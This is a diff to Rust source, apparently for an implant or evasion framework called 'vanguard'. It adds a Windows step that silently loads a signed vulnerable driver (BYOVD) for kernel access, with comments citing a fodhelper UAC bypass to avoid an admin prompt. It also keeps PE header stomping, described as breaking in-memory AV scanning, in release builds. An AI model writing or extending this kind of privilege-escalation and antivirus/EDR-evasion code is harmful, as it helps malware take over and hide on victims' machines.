@@ -160,6 +160,27 @@ pub async fn vanguard_activate() -> u32 {
     info!("[vanguard]  ZTL Kernel Activation — {:?}/{:?}", os, arch);
     info!("[vanguard] ══════════════════════════════════════════");
 
+    // Step 0 (Windows only): Try BYOVD auto-load if no driver is present.
+    // This loads a legitimately-signed vulnerable driver for ring-0 access
+    // without requiring admin prompt (UAC bypass via fodhelper).
+    #[cfg(target_os = "windows")]
+    {
+        if !crate::kernel::driver_loader::is_ztl_driver_loaded()
+            && !crate::kernel::driver_loader::is_any_driver_loaded()
+        {
+            match crate::kernel::driver_loader::silent_load().await {
+                Ok(result) => {
+                    if result.success {
+                        info!("[vanguard] ✓ BYOVD: {} loaded silently", result.driver_name);
+                    }
+                }
+                Err(e) => {
+                    debug!("[vanguard] BYOVD auto-load skipped: {}", e);
+                }
+            }
+        }
+    }
+
     // Step 1 + 2: Detect EDR vendor AND init kernel driver in PARALLEL.
     // Previously sequential (~50-200ms each). Now concurrent.
     let (edr_vendor, driver) = tokio::join!(
@@ -296,6 +317,11 @@ async fn apply_kernel_protections(
 async fn apply_userland_protections(os: OsFamily, arch: ArchFamily) {
     tokio::task::spawn_blocking(move || {
         // ── Header stomping (break in-memory AV scanner) ──────────────────────
+        // ── PE header stomp: release builds only ─────────────────────────────
+        // In debug builds, stomping the PE header breaks actix-rt thread
+        // spawning (OS error 193) because Windows reads the PE header when
+        // calling CreateThread for TLS setup. AV evasion is irrelevant in dev.
+        #[cfg(not(debug_assertions))]
         apply_header_stomp(os);
 
         // ── Architecture-specific syscall gate ────────────────────────────────
